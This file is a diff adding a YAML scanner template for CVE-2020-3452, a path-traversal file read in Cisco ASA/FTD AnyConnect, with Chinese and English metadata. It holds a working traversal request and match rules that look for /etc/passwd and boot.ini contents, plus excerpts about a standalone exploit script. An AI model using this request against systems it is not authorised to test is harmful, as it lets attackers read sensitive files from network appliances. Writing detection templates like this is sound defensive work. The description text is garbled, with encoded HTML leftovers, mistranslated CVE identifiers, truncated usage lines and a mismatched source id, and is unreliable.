@@ -1,0 +1,110 @@
+Id:
+VulnIde: 'vuln-Tss-5375'
+Name: 'cve-2020-3452-Cisco ASA/FTD AnyConnect 文件读取漏洞'
+CVEId: 'cve-2020-3452'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/+CSCOT+/translation-table?type=mst&textdomain=%2bCSCOE%2b/${FILE}&default-language&lang=../'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】cve-2020-3452-Cisco ASA/FTD AnyConnect 文件读取漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#CVE - 2020 - 3452 - 利用%3Cbr%3E
+  仅用于教育目的！%3Cbr%3E
+  只是基本的漏洞利用，滥用UTE-2020-3452来列举在CISCO ASA/FLEX应用程序的Web目录中访问的标准文件。%3C/p%3E
+  %3Cp%3E##用途：%3Cbr%3E
+  默认情况下，这使用根据Metasploit框架（https://github.com/rapid7/metasploit-framework/blob/master/documentation/modules/auxiliary/scanner/http/cisco_directory_traversal.md）中“UTE-2018-0296”的示例输出构建的文件列表。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EUsage: cve-2020-3452.sh <target ip/hostname> <optional_file_name>.txt
+  Example#1: cve-2020-3452.sh mytarget.com
+  Example#2: cve-2020-3452.sh mytarget.com cisco_asa_file_list.txt
+  Files that are downloaded will be in the newly created 'cisco_asa_files' directory
+  %3C/pre%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # CVE-2020-3452-Exploit
+  For Educational Purpose ONLY!  
+  Just basic exploit abusing CVE-2020-3452 to enumerate the standard files accessible in the Web Directory of CISCO ASA/FTD applicances.
+  ## Usage:
+  By default this uses a file list constructed from sample output from `CVE-2018-0296` in the Metasploit Framework (https://github.com/rapid7/metasploit-framework/blob/master/documentation/modules/auxiliary/scanner/http/cisco_directory_traversal.md).
+  ```
+  Usage: cve-2020-3452.sh <target ip/hostname> <optional_file_na
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-9049）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109049
+  https://github.com/iveresk/cve-2020-3452
+  https://github.com/rapid7/metasploit-framework/blob/master/documentation/modules/auxiliary/scanner/http/cisco_directory_traversal.md）中“UTE-2018-0296”的示例输出构建的文件列表。%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: cve-2020-3452-Cisco ASA/FTD AnyConnect 文件读取漏洞
+    Description: |
+      【语料描述】cve-2020-3452-Cisco ASA/FTD AnyConnect 文件读取漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#CVE - 2020 - 3452 - 利用%3Cbr%3E
+      仅用于教育目的！%3Cbr%3E
+      只是基本的漏洞利用，滥用UTE-2020-3452来列举在CISCO ASA/FLEX应用程序的Web目录中访问的标准文件。%3C/p%3E
+      %3Cp%3E##用途：%3Cbr%3E
+      默认情况下，这使用根据Metasploit框架（https://github.com/rapid7/metasploit-framework/blob/master/documentation/modules/auxiliary/scanner/http/cisco_directory_traversal.md）中“UTE-2018-0296”的示例输出构建的文件列表。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EUsage: cve-2020-3452.sh <target ip/hostname> <optional_file_name>.txt
+      Example#1: cve-2020-3452.sh mytarget.com
+      Example#2: cve-2020-3452.sh mytarget.com cisco_asa_file_list.txt
+      Files that are downloaded will be in the newly created 'cisco_asa_files' directory
+      %3C/pre%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # CVE-2020-3452-Exploit
+      For Educational Purpose ONLY!  
+      Just basic exploit abusing CVE-2020-3452 to enumerate the standard files accessible in the Web Directory of CISCO ASA/FTD applicances.
+      ## Usage:
+      By default this uses a file list constructed from sample output from `CVE-2018-0296` in the Metasploit Framework (https://github.com/rapid7/metasploit-framework/blob/master/documentation/modules/auxiliary/scanner/http/cisco_directory_traversal.md).
+      ```
+      Usage: cve-2020-3452.sh <target ip/hostname> <optional_file_na
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-9049）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-9049)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-9049). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
